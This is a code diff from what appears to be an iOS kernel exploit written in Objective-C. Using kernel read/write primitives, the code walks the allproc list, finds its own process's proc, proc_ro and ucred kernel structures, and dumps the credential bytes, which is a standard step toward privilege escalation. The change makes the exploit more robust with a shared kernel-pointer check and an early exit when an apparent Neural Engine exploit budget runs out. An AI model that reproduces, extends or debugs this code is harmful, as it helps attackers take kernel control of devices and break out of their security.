@@ -1504,13 +1504,11 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     [self append:[NSString stringWithFormat:
         @"INTEGRAL magic=0x%08x allproc_valid=%d",
         (uint32_t)(kernelMagic & 0xffffffffULL),
-        // v74: kernel heap pointers are 0xffffffdd../0xffffffde.., not just 0xfffffff0..
-        (allprocVal > 0xffffffc000000000ULL && allprocVal < 0xfffffffffffffffeULL) ? 1 : 0]];
+        [self chainLooksLikeKernelPointer:allprocVal] ? 1 : 0]];
 
     // Accept EITHER: magic matches OR allproc looks like a valid pointer.
     BOOL magicOk = (kernelMagic & 0xffffffffULL) == 0xfeedfacfULL;
-    BOOL allprocOk = allprocVal > 0xffffffc000000000ULL &&
-                     allprocVal < 0xfffffffffffffffeULL;
+    BOOL allprocOk = [self chainLooksLikeKernelPointer:allprocVal];
     if (!magicOk && !allprocOk) {
         [self append:@"INTEGRAL FATAL neither kernel magic nor allproc valid"];
         krw_kread_bulk_session_end();
@@ -1550,6 +1548,13 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         (unsigned long long)myUcred);
     [self append:[NSString stringWithFormat:
         @"A2 proc=%#llx proc_ro=%#llx ucred=%#llx", p, myProcRo, myUcred]];
+
+    // v74: bail early if our own proc chain is broken (ANE exhausted)
+    if (!resolved || ![self chainLooksLikeKernelPointer:myUcred]) {
+        [self append:@"A2 BAIL our proc chain incomplete — ANE budget likely exhausted"];
+        krw_kread_bulk_session_end();
+        return KRWStatusANEExhausted;
+    }
 
     // A3: Dump ucred 0x60 bytes
     uint8_t myUcredWindow[0x60];
